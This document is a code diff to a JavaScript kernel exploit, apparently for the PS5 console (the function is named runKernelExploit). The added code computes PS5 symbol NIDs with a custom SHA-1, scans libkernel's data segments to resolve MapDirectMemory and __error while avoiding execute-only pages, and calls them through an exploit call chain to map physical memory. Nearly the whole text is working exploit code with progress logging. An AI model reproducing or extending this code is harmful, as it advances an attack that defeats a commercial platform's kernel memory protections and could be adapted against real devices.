@@ -48,6 +48,58 @@ const MAGIC = [0xC0FFEE42, 0xDEADBEEF, 0x41545244, 0xBADC0DE5];
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
+const NID_CHARSET = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+-";
+const NID_SALT = [0x51, 0x8d, 0x64, 0xa6, 0x35, 0xde, 0xd8, 0xc1, 0xe6, 0xb0, 0x39, 0xb1, 0xc3, 0xe5, 0x52, 0x30];
+const NID_MAP_DIRECT = "L-Q3LEjIbgA";
+const NID_ERROR = "9BcDykPmo1I";
+
+function sha1Bytes(bytes) {
+  const msg = Array.from(bytes);
+  const bitLen = msg.length * 8;
+  msg.push(0x80);
+  while ((msg.length % 64) !== 56) msg.push(0);
+  for (let i = 7; i >= 0; i--) msg.push((bitLen / Math.pow(256, i)) & 0xff);
+  let h0 = 0x67452301, h1 = 0xefcdab89, h2 = 0x98badcfe, h3 = 0x10325476, h4 = 0xc3d2e1f0;
+  const rol = (x, n) => ((x << n) | (x >>> (32 - n))) >>> 0;
+  for (let off = 0; off < msg.length; off += 64) {
+    const w = new Uint32Array(80);
+    for (let i = 0; i < 16; i++) {
+      w[i] = ((msg[off + i * 4] << 24) | (msg[off + i * 4 + 1] << 16) |
+              (msg[off + i * 4 + 2] << 8) | msg[off + i * 4 + 3]) >>> 0;
+    }
+    for (let i = 16; i < 80; i++) w[i] = rol(w[i - 3] ^ w[i - 8] ^ w[i - 14] ^ w[i - 16], 1);
+    let a = h0, b = h1, c = h2, d = h3, e = h4;
+    for (let i = 0; i < 80; i++) {
+      let f, k;
+      if (i < 20) { f = (b & c) | (~b & d); k = 0x5a827999; }
+      else if (i < 40) { f = b ^ c ^ d; k = 0x6ed9eba1; }
+      else if (i < 60) { f = (b & c) | (b & d) | (c & d); k = 0x8f1bbcdc; }
+      else { f = b ^ c ^ d; k = 0xca62c1d6; }
+      const t = (rol(a, 5) + f + e + k + w[i]) >>> 0;
+      e = d; d = c; c = rol(b, 30); b = a; a = t;
+    }
+    h0 = (h0 + a) >>> 0; h1 = (h1 + b) >>> 0; h2 = (h2 + c) >>> 0; h3 = (h3 + d) >>> 0; h4 = (h4 + e) >>> 0;
+  }
+  const out = new Uint8Array(20);
+  [h0, h1, h2, h3, h4].forEach((h, i) => {
+    out[i * 4] = h >>> 24; out[i * 4 + 1] = h >>> 16; out[i * 4 + 2] = h >>> 8; out[i * 4 + 3] = h;
+  });
+  return out;
+}
+
+function ps5Nid(name) {
+  const bytes = [];
+  for (let i = 0; i < name.length; i++) bytes.push(name.charCodeAt(i) & 0xff);
+  const digest = sha1Bytes(bytes.concat(NID_SALT));
+  let s = "";
+  for (let i = 0; i < 9; i += 3) {
+    const v = (digest[7 - i] << 16) | (digest[7 - i - 1] << 8) | digest[7 - i - 2];
+    s += NID_CHARSET[(v >>> 18) & 63] + NID_CHARSET[(v >>> 12) & 63] +
+         NID_CHARSET[(v >>> 6) & 63] + NID_CHARSET[v & 63];
+  }
+  return s.slice(0, 11);
+}
+
 function cfg() {
   const c = window.GCIB_CFG || {};
   return {
@@ -134,20 +186,134 @@ export async function runKernelExploit(p, chain, log) {
       (paIo.hi === 0xffffffff && paIo.low === 0xffffffff))
     throw new Error("dmem alloc failed");
 
-  // libkernel header/.text pages are execute-only (XOM) on PS5 — never data-read them.
+  // libkernel header/.text pages (offsets < 0x48000) are execute-only (XOM).
+  // All reads below are hard-clamped to [base + 0x48000, base + 0x100000).
   const isBadVa = (va) => !va || (va.hi >>> 0) >= 0x8000 ||
     (va.hi === 0 && (va.low >>> 0) < 0x10000);
 
+  const resolveLkSymbols = async () => {
+    const out = { mapDirect: null, error: null };
+    const base = p.libKernelBase;
+    const RO_MIN = 0x48000, RO_MAX = 0x100000;
+    const inRo = (off, len) => off >= RO_MIN && len >= 0 && off + len <= RO_MAX;
+    const relOff = (v) => {
+      if (!v || v.hi === 0) {
+        const o = v ? v.low >>> 0 : -1;
+        if (inRo(o, 1)) return o;
+      }
+      if (v) {
+        const borrow = (v.low >>> 0) < (base.low >>> 0) ? 1 : 0;
+        if (((v.hi - base.hi - borrow) >>> 0) === 0) {
+          const o = (v.low - base.low) >>> 0;
+          if (inRo(o, 1)) return o;
+        }
+      }
+      return -1;
+    };
+    const readStr = (off, maxLen) => {
+      let s = "";
+      for (let i = 0; i < maxLen && inRo(off + i, 1); i++) {
+        const c = p.read1(base.add32(off + i));
+        if (!c) break;
+        s += String.fromCharCode(c);
+      }
+      return s;
+    };
+
+    const nids = { [NID_MAP_DIRECT]: "mapDirect", [NID_ERROR]: "error" };
+    let strOff = -1, strSz = 0, symOff = -1, dynOff = -1, nchain = 4096;
+    for (const [scanLo, scanHi] of [[0x68000, 0x78000], [0x78000, 0x90000], [0x48000, 0x68000]]) {
+      for (let off = scanLo; off < scanHi - 16 && dynOff < 0; off += 8) {
+        const t0 = p.read8(base.add32(off));
+        if (t0.hi !== 0 || t0.low !== 5) continue; // DT_STRTAB anchor
+        let sOff = relOff(p.read8(base.add32(off + 8))), syOff = -1, sz = 0, nc = 0, terminated = false;
+        for (let j = -64; j <= 64; j++) {
+          const eOff = off + j * 16;
+          if (!inRo(eOff, 16)) break;
+          const tag = p.read8(base.add32(eOff)), val = p.read8(base.add32(eOff + 8));
+          if (tag.hi === 0 && tag.low === 0) {
+            if (j > 0) { terminated = true; break; }
+            continue;
+          }
+          if (tag.hi !== 0) continue;
+          if (tag.low === 6) syOff = relOff(val);
+          else if (tag.low === 10 && val.hi === 0) sz = val.low >>> 0;
+          else if (tag.low === 4) {
+            const hOff = relOff(val);
+            if (inRo(hOff, 8)) nc = Math.min(p.read4(base.add32(hOff + 4)) >>> 0, 4096);
+          }
+        }
+        if (terminated && sz >= 0x100 && sz <= 0x80000 && inRo(sOff, sz) && inRo(syOff, 24)) {
+          dynOff = off; strOff = sOff; symOff = syOff; strSz = sz;
+          if (nc > 0) nchain = nc;
+        }
+      }
+      if (dynOff >= 0) break;
+    }
+    if (dynOff < 0) {
+      await say("PT_DYNAMIC not found in RW/R data window");
+      return out;
+    }
+    await say("PT_DYNAMIC @ +" + dynOff.toString(16) + " strtab=+" + strOff.toString(16) + " sz=0x" + strSz.toString(16) + " nchain=" + nchain);
+
+    const wantOffs = {};
+    for (let off = 0; off + 12 <= strSz; off++) {
+      if (p.read1(base.add32(strOff + off + 11)) !== 0x23) continue; // '#'
+      const id = readStr(strOff + off, 11);
+      if (nids[id]) {
+        wantOffs[off] = nids[id];
+        await say("found NID " + id + " (" + nids[id] + ") @ strtab+" + off);
+      }
+      off += 10;
+    }
+    const keys = Object.keys(wantOffs);
+    if (!keys.length) return out;
+
+    for (let i = 0; i < nchain && Object.keys(wantOffs).length > 0; i++) {
+      const so = symOff + i * 24;
+      if (!inRo(so, 24)) break;
+      const stName = p.read4(base.add32(so)) >>> 0;
+      if (wantOffs[stName] === undefined) continue;
+      const stVal = p.read8(base.add32(so + 8));
+      const sv = stVal.low >>> 0;
+      if (stVal.hi !== 0 || sv < 0x1000 || sv >= RO_MIN) continue; // code VA: jumped to, never read
+      out[wantOffs[stName]] = base.add32(sv);
+      delete wantOffs[stName];
+    }
+    return out;
+  };
+
+  await say("resolving libkernel NIDs via data segments (no XOM reads)...");
+  const syms = await resolveLkSymbols();
+  await say("MapDirectMemory=" + (syms.mapDirect ? hex(syms.mapDirect) : "null") +
+      " __error=" + (syms.error ? hex(syms.error) : "null"));
+
+  const getErrno = async () => {
+    if (!syms.error) return -1;
+    const ep = await chain.call(syms.error);
+    if (!ep || (ep.hi >>> 0) >= 0x8000 || (ep.hi === 0 && (ep.low >>> 0) < 0x10000)) return -1;
+    return p.read4(ep) >>> 0;
+  };
+
   const mapDmem = async (pa, label) => {
+    if (syms.mapDirect) {
+      for (const prot of [PROT_SCE_ALL, PROT_RW]) {
+        const outBuf = p.malloc(0x10, 1);
+        p.write8(outBuf, new int64(0, 0));
+        await say("calling MapDirectMemory " + label + " prot=0x" + prot.toString(16) + "...");
+        const rc = await chain.call(syms.mapDirect, outBuf, PAGE, prot, 0, pa, PAGE);
+        const va = p.read8(outBuf);
+        await say(label + " MapDirectMemory prot=0x" + prot.toString(16) + " rc=" + hex(rc) + " va=" + hex(va));
+        if ((rc.low >>> 0) === 0 && (rc.hi >>> 0) === 0 && !isBadVa(va)) return va;
+      }
+    }
     for (const prot of [PROT_SCE_ALL, PROT_RW]) {
-      await say("calling mmap_dmem(628) " + label + " prot=0x" + prot.toString(16) + "...");
       const va1 = await chain.syscall(SYS_MMAP_DMEM, 0, PAGE, prot, MAP_SHARED, dmfd, pa);
       await say(label + " mmap_dmem prot=0x" + prot.toString(16) + " ret=" + hex(va1));
       if (!isBadVa(va1)) return va1;
 
-      await say("calling raw mmap(477) " + label + " prot=0x" + prot.toString(16) + "...");
       const va2 = await chain.syscall(SYS_MMAP, 0, PAGE, prot, MAP_SHARED, dmfd, pa);
-      await say(label + " raw mmap prot=0x" + prot.toString(16) + " ret=" + hex(va2));
+      await say(label + " raw mmap prot=0x" + prot.toString(16) + " ret=" + hex(va2) + " errno=" + (await getErrno()));
       if (!isBadVa(va2)) return va2;
     }
     return new int64(0xffffffff, 0xffffffff);
